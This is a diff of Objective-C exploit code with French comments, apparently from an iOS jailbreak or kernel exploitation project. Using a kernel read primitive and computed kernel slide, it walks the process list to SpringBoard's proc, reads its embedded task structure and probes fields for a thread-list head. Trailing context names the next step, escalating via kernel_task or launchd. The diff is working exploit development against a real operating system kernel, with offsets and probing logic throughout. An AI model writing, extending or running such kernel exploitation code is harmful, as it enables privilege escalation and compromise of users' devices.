@@ -1660,15 +1660,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v142: B1b -- MESURE PURE: balayage large autour du noeud de liste.
+    // v143: B1b -- MESURE PURE: ou est la tete de liste des threads ?
     //
-    // v141 a montre que ni q+0x28 ni q+0x30 n'est un port (leurs premiers mots
-    // valent 0xd8d8014400000ded et 0xc4c4014400000002, pas 0x2200005b).  Le
-    // port de controle n'est donc pas dans la plage q+0x00..q+0x88.
+    // v142 a montre que task+0x50 n'est PAS la liste des threads : le pointeur
+    // qu'on y lit menerait a une structure de systeme de fichiers (premier mot
+    // = « apfs_ckp »).  Nos notes le disaient deja : v17 avait infirme
+    // task_threads = 0x50, et je l'ai reutilise a tort.
     //
-    // On balaie q-0x100 .. q+0x100 (0x200 octets = 32 fenetres de 16 octets) et
-    // on teste CHAQUE mot canonique contre la signature d'un port : le premier
-    // mot de l'objet pointe doit valoir 0x2200005b (mesure v119).
+    // Signature exacte d'une tete de liste doublement chainee : pour un champ a
+    // task+O dont la valeur est q, le maillon PRECEDENT du premier element
+    // pointe vers la tete, donc *(q + 0x08) == task + O.  C'est ce qu'on teste.
     //
     // Aucune ecriture noyau.  Chaque adresse est verifiee canonique avant
     // lecture.
@@ -1684,7 +1685,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const int B1B_BUDGET = 46;
     const uint64_t kDescStatic = UINT64_C(0xfffffff00b834318);
     const uint32_t kTargetPid = 37;
-    const uint64_t kPortSignature = UINT64_C(0x2200005b);
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
 
@@ -1702,7 +1702,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         KRWInfo info = krw_info();
         uint64_t slide = info.kernelSlide;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v142 slide=%#llx selfpid=%d cible=%u",
+            @"B1b_SYNC v143 slide=%#llx selfpid=%d cible=%u",
             slide, getpid(), kTargetPid]];
 
         // ===== S1: le proc de SpringBoard, par le hash PID, garde =====
@@ -1727,7 +1727,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             b1bOps++;
         }
         uint64_t targetProc = 0;
-        for (int step = 0; step < 8 && b1bOps < B1B_BUDGET - 38; step++) {
+        for (int step = 0; step < 8 && b1bOps < B1B_BUDGET - 34; step++) {
             if (!link) break;
             uint64_t dec = dec39(link);
             if (!safe(dec) || !safe(dec + 0x18) || !safe(dec + 0x10)) break;
@@ -1759,65 +1759,62 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S2: la tache (embarquee a proc+0x768) et le noeud de liste =====
+        // ===== S2: la tache (embarquee a proc+0x768), 0x00..0x100 =====
         uint64_t task = targetProc + 0x768;
-        if (!safe(task) || !safe(task + 0x50)) {
-            [self writeRunLog:@"S2 ABORT task invalide"];
+        if (!safe(task)) {
+            [self writeRunLog:@"S2 ABORT task non canonique"];
             goto b1b_done;
         }
-        uint64_t queueVal = 0;
-        krw_kreadbuf(task + 0x50, &queueVal, sizeof(queueVal));
-        b1bOps++;
-        uint64_t q = dec39(queueVal);
         [self writeRunLog:[NSString stringWithFormat:
-            @"S2 proc=%#llx task=%#llx q=%#llx safe=%d ops=%d",
-            targetProc, task, q, safe(q) ? 1 : 0, b1bOps]];
-        if (!safe(q)) {
-            [self writeRunLog:@"S2 ABORT noeud de liste non canonique"];
-            goto b1b_done;
-        }
+            @"S2 proc=%#llx task=%#llx ops=%d", targetProc, task, b1bOps]];
 
-        // ===== S3: balayage q-0x100 .. q+0x100, 32 fenetres =====
-        uint64_t base = (q - 0x100) & ~UINT64_C(0xF);
-        uint64_t cands[16];
-        int nCand = 0;
-        for (int w = 0; w < 32 && b1bOps < B1B_BUDGET - 12; w++) {
-            uint64_t addr = base + (uint64_t)w * 16;
+        uint64_t fields[32];
+        uint64_t fieldAddr[32];
+        int nField = 0;
+        for (int w = 0; w < 16 && b1bOps < B1B_BUDGET - 14; w++) {
+            uint64_t addr = task + (uint64_t)w * 16;
             if (!safe(addr)) continue;
             uint64_t pair[2] = {0, 0};
             int st = krw_kreadbuf(addr, pair, sizeof(pair));
             b1bOps++;
             if (st != KRWStatusOK) continue;
             for (int k = 0; k < 2; k++) {
-                if (!safe(pair[k])) continue;
-                int64_t off = (int64_t)(addr + (uint64_t)k * 8) - (int64_t)q;
+                uint64_t v = pair[k];
+                uint64_t d = dec39(v);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_CANON q%+#llx = %#llx", (long long)off, pair[k]]];
-                if (nCand < 16) cands[nCand++] = pair[k];
+                    @"S2_W task+%#04x=%#llx canon=%d dec=%#llx",
+                    w * 16 + k * 8, v, safe(v) ? 1 : 0, d]];
+                if (safe(d) && nField < 32) {
+                    fields[nField] = d;
+                    fieldAddr[nField] = addr + (uint64_t)k * 8;
+                    nField++;
+                }
             }
         }
 
-        // ===== S4: chaque candidat, teste par la signature d'un port =====
-        for (int i = 0; i < nCand && b1bOps < B1B_BUDGET - 1; i++) {
-            uint64_t obj = cands[i];
-            uint64_t first = 0;
-            int st = krw_kreadbuf(obj, &first, sizeof(first));
+        // ===== S3: la signature de tete de liste =====
+        for (int i = 0; i < nField && b1bOps < B1B_BUDGET - 2; i++) {
+            uint64_t q = fields[i];
+            uint64_t prevAddr = q + 0x08;
+            if (!safe(prevAddr)) continue;
+            uint64_t prev = 0;
+            int st = krw_kreadbuf(prevAddr, &prev, sizeof(prev));
             b1bOps++;
-            int64_t off = 0;
+            uint64_t pd = dec39(prev);
+            BOOL isHead = (st == KRWStatusOK && pd == fieldAddr[i]);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S4_TEST cand[%d]=%#llx first=%#llx st=%d isPort=%d",
-                i, obj, first, st, (first == kPortSignature) ? 1 : 0]];
-            (void)off;
+                @"S3_HEAD i=%d task+%#llx q=%#llx prev=%#llx match=%d ops=%d",
+                i, fieldAddr[i] - task, q, pd, isHead ? 1 : 0, b1bOps]];
         }
         [self writeRunLog:[NSString stringWithFormat:
-            @"S4_RESULT nCand=%d ops=%d budget=%d", nCand, b1bOps, B1B_BUDGET]];
+            @"S3_RESULT nField=%d ops=%d budget=%d", nField, b1bOps, B1B_BUDGET]];
 
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v142: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v143: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
